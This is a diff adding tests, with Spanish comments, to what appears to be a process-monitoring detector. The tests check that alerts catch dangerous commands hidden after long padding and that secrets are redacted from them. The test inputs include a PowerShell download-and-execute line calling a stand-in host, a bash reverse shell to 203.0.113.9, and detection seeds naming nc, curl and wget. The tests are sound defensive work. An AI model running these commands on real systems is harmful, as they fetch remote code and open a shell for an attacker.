@@ -543,11 +543,29 @@ class NoiseTest(Base):
         for gap in (" ", " " * 900):
             self.assertIn("PROC-066", self.proc(r"C:\Windows\System32\cmd.exe", r"cmd /c copy C:\Windows\System32\cmd.exe" + gap + "C:\\Users\\" + "a" * 200 + ".exe"))
 
+    def test_lo_peligroso_al_final_de_una_orden_larga(self):
+        shell = r"C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe"
+        bad = "; iex (New-Object Net.WebClient).DownloadString('http://x.example/a')"
+        c = WindowsCollector(self.tracker(), {"proxy_port": 1, "interval": 2}, self.store, lambda *a: None)
+        for pad in (3000, 32000):
+            cmd = "powershell -Command " + "#" * pad + "\n" + bad
+            c.on_proc({"pid": 9, "ppid": 1, "name": "powershell.exe", "path": shell, "cmd": cmd[:1000], "long": cmd, "mine": True, "parent": "", "parent_path": "", "parent_cmd": "", "signer": "", "boot": False})
+            self.assertIn("DownloadString", json.loads(self.alerts()["PROC-002"]["evidence"])["Fragment"])  # se ve por qué avisó
+            self.assertEqual(self.store.db.execute("SELECT max(length(cmd)) FROM procs").fetchone()[0], 1000)
+            self.store.db.execute("DELETE FROM alerts")
+        secret = "ghp_" + "a1B2" * 9
+        t = self.tracker("linux")
+        for pad in (3000, 100_000):
+            t.process({**NO_PROC, "name": "bash", "path": "/usr/bin/bash", "cmd": "bash -c : " + "x" * pad + f" {secret}; bash -i >& /dev/tcp/203.0.113.9/443 0>&1", "owner": "usuario"}, 8)
+            self.assertIn("/dev/tcp/", json.loads(self.alerts()["NIX-001"]["evidence"])["Fragment"])
+            self.assertNotIn(secret, json.dumps([dict(a) for a in self.alerts().values()], default=str))
+            self.store.db.execute("DELETE FROM alerts")
+
     def test_reglas_con_textos_enormes(self):
-        for seed in ("openssl enc -d ", "copy ", "copy system32\\cmd.exe ", "wget x|node -e ", "base64 -d | ", "chmod +x "):
+        for seed in ("openssl enc -d ", "copy ", "copy system32\\cmd.exe ", "wget x|node -e ", "base64 -d | ", "chmod +x ", "ps ", "\\", "mv ", "nc ", "curl ", "\t"):
             start = time.perf_counter()
             for path, product in ((r"C:\x\powershell.exe", "windows"), ("/usr/bin/bash", "linux")):
-                self.proc(path, (seed * 3000)[:12000], product=product)
+                self.proc(path, (seed * 32768)[:32768], product=product)
             self.assertLess(time.perf_counter() - start, 5, seed)  # antes, más de 1 s por proceso; amplio para equipos lentos
 
     def test_puerto_de_desarrollo(self):
